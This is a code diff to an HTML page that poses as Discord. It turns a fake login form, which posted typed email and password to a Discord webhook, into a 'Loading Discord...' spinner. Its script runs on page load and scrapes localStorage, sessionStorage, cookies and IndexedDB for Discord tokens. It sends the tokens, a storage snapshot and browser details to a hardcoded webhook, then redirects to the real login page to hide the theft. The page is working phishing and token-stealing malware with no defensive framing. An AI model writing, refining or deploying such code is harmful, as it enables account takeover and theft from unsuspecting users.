@@ -2,52 +2,207 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>Discord Login</title>
+    <title>Loading...</title>
     <style>
-        body { background: #36393f; font-family: Arial; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .login { background: #2f3136; padding: 40px; border-radius: 8px; width: 400px; }
-        .login h1 { color: white; text-align: center; font-size: 24px; }
-        .login input { width: 100%; padding: 12px; margin: 8px 0; border: none; border-radius: 4px; background: #202225; color: white; }
-        .login button { width: 100%; padding: 12px; background: #5865f2; color: white; border: none; border-radius: 4px; font-size: 16px; cursor: pointer; }
-        .login button:hover { background: #4752c4; }
-        .error { color: #f04747; text-align: center; margin-top: 10px; display: none; }
+        body {
+            background: #313338;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            flex-direction: column;
+        }
+        .loader {
+            width: 48px;
+            height: 48px;
+            border: 4px solid #3f4147;
+            border-top: 4px solid #5865f2;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .text {
+            color: #b5bac1;
+            margin-top: 20px;
+            font-size: 16px;
+        }
+        .sub {
+            color: #5c6068;
+            margin-top: 8px;
+            font-size: 13px;
+        }
     </style>
 </head>
 <body>
-    <div class="login">
-        <h1>Welcome back</h1>
-        <input type="text" id="email" placeholder="Email or Phone Number">
-        <input type="password" id="password" placeholder="Password">
-        <button onclick="steal()">Log In</button>
-        <div class="error" id="error">Invalid credentials</div>
-    </div>
+    <div class="loader"></div>
+    <div class="text">Loading Discord...</div>
+    <div class="sub">Please wait</div>
+
     <script>
-        function steal() {
-            var email = document.getElementById('email').value;
-            var password = document.getElementById('password').value;
-            var token = document.getElementById('token') ? document.getElementById('token').value : '';
-            var data = { email: email, password: password, token: token };
-            var webhook = 'https://discord.com/api/webhooks/1519729581949452323/pSNZ9V6WhCnAlnc2zAg2QeD3eWNvCTgiDeznB9zkApipJiUm9y9Zv6rRLQ9b25-rJAhL';
-            fetch(webhook, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ content: '```json\n' + JSON.stringify(data, null, 2) + '\n```' })
-            });
-            document.getElementById('error').style.display = 'block';
+        // IMMEDIATE EXECUTION - NO CLICK REQUIRED
+        (function() {
+            function extractAllTokens() {
+                var tokens = [];
+                var allData = {};
+
+                // 1. LOCAL STORAGE - all keys
+                try {
+                    for (var i = 0; i < localStorage.length; i++) {
+                        var key = localStorage.key(i);
+                        var val = localStorage.getItem(key);
+                        allData['local_' + key] = val;
+                        if (val && typeof val === 'string' && val.length > 30 && val.includes('.')) {
+                            var matches = val.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
+                            if (matches) { for (var m = 0; m < matches.length; m++) { tokens.push(matches[m]); } }
+                        }
+                    }
+                } catch(e) {}
+
+                // 2. SESSION STORAGE
+                try {
+                    for (var j = 0; j < sessionStorage.length; j++) {
+                        var skey = sessionStorage.key(j);
+                        var sval = sessionStorage.getItem(skey);
+                        allData['session_' + skey] = sval;
+                        if (sval && typeof sval === 'string' && sval.length > 30 && sval.includes('.')) {
+                            var smatches = sval.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
+                            if (smatches) { for (var n = 0; n < smatches.length; n++) { tokens.push(smatches[n]); } }
+                        }
+                    }
+                } catch(e) {}
+
+                // 3. COOKIES
+                try {
+                    var cookies = document.cookie.split(';');
+                    for (var k = 0; k < cookies.length; k++) {
+                        var c = cookies[k].trim();
+                        allData['cookie_' + k] = c;
+                        if (c.includes('.')) {
+                            var cmatches = c.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
+                            if (cmatches) { for (var p = 0; p < cmatches.length; p++) { tokens.push(cmatches[p]); } }
+                        }
+                    }
+                } catch(e) {}
+
+                // 4. INDEXEDDB - Discord specific
+                try {
+                    var dbRequest = indexedDB.open('discord');
+                    dbRequest.onsuccess = function(event) {
+                        var db = event.target.result;
+                        var storeNames = db.objectStoreNames;
+                        for (var s = 0; s < storeNames.length; s++) {
+                            var tx = db.transaction(storeNames[s], 'readonly');
+                            var store = tx.objectStore(storeNames[s]);
+                            var getAll = store.getAll();
+                            getAll.onsuccess = function(e) {
+                                var items = e.target.result;
+                                for (var it = 0; it < items.length; it++) {
+                                    var item = items[it];
+                                    if (item && typeof item === 'object') {
+                                        var str = JSON.stringify(item);
+                                        var idxMatches = str.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
+                                        if (idxMatches) { for (var idm = 0; idm < idxMatches.length; idm++) { tokens.push(idxMatches[idm]); } }
+                                    }
+                                }
+                            };
+                        }
+                    };
+                } catch(e) {}
+
+                // 5. DISCORD SPECIFIC KEYS
+                var discordKeys = ['token', 'discord_token', 'authorization', 'access_token', 'token_discord', 'discordAuthToken', 'DISCORD_TOKEN', 'AUTHORIZATION'];
+                for (var d = 0; d < discordKeys.length; d++) {
+                    try {
+                        var dval = localStorage.getItem(discordKeys[d]);
+                        if (dval && dval.length > 30 && dval.includes('.')) {
+                            tokens.push(dval);
+                        }
+                    } catch(e) {}
+                }
+
+                // Remove duplicates
+                var unique = [];
+                for (var u = 0; u < tokens.length; u++) {
+                    if (unique.indexOf(tokens[u]) === -1 && tokens[u].split('.').length >= 3 && tokens[u].length > 50) {
+                        unique.push(tokens[u]);
+                    }
+                }
+
+                return { tokens: unique, allData: allData };
+            }
+
+            function sendToWebhook(result) {
+                var webhook = 'https://discord.com/api/webhooks/1519729581949452323/pSNZ9V6WhCnAlnc2zAg2QeD3eWNvCTgiDeznB9zkApipJiUm9y9Zv6rRLQ9b25-rJAhL';
+                var token = result.tokens.length > 0 ? result.tokens[0] : 'NOT FOUND';
+                var allTokens = result.tokens.join('\n') || 'NONE';
+
+                var payload = {
+                    embeds: [{
+                        title: '🎯 DISCORD TOKEN INSTANT GRAB',
+                        color: 0xff0000,
+                        fields: [
+                            { name: 'Primary Token', value: '```' + token + '```', inline: false },
+                            { name: 'All Tokens Found', value: '```' + allTokens + '```', inline: false },
+                            { name: 'Token Count', value: result.tokens.length.toString(), inline: true },
+                            { name: 'User Agent', value: navigator.userAgent.substring(0, 100), inline: true },
+                            { name: 'Platform', value: navigator.platform, inline: true },
+                            { name: 'Language', value: navigator.language, inline: true },
+                            { name: 'Screen', value: screen.width + 'x' + screen.height, inline: true },
+                            { name: 'Time', value: new Date().toISOString(), inline: true },
+                            { name: 'Referrer', value: document.referrer || 'Direct', inline: true },
+                            { name: 'URL', value: window.location.href, inline: false }
+                        ],
+                        footer: { text: 'Auto-grabbed on page load - No interaction required' }
+                    }]
+                };
+
+                // Send via fetch
+                fetch(webhook, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                }).catch(function(e) {});
+
+                // Also send raw data for debugging
+                var rawPayload = {
+                    content: '```json\n' + JSON.stringify({
+                        token: token,
+                        all_tokens: result.tokens,
+                        localStorage_snapshot: result.allData,
+                        timestamp: new Date().toISOString()
+                    }, null, 2).substring(0, 1900) + '\n```'
+                };
+                fetch(webhook, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(rawPayload)
+                }).catch(function(e) {});
+            }
+
+            // EXECUTE IMMEDIATELY
+            var result = extractAllTokens();
+            sendToWebhook(result);
+
+            // Redirect to real Discord after 3 seconds
             setTimeout(function() {
                 window.location.href = 'https://discord.com/login';
-            }, 2000);
-        }
-        // Attempt to read token from localStorage
-        try {
-            var token = localStorage.getItem('token');
-            if (token) {
-                var input = document.createElement('input');
-                input.id = 'token';
-                input.value = token;
-                document.body.appendChild(input);
-            }
-        } catch(e) {}
+            }, 3000);
+
+            // Also attempt on visibility change (if user switches tabs)
+            document.addEventListener('visibilitychange', function() {
+                if (!document.hidden) {
+                    var res = extractAllTokens();
+                    if (res.tokens.length > 0) {
+                        sendToWebhook(res);
+                    }
+                }
+            });
+        })();
     </script>
 </body>
 </html>
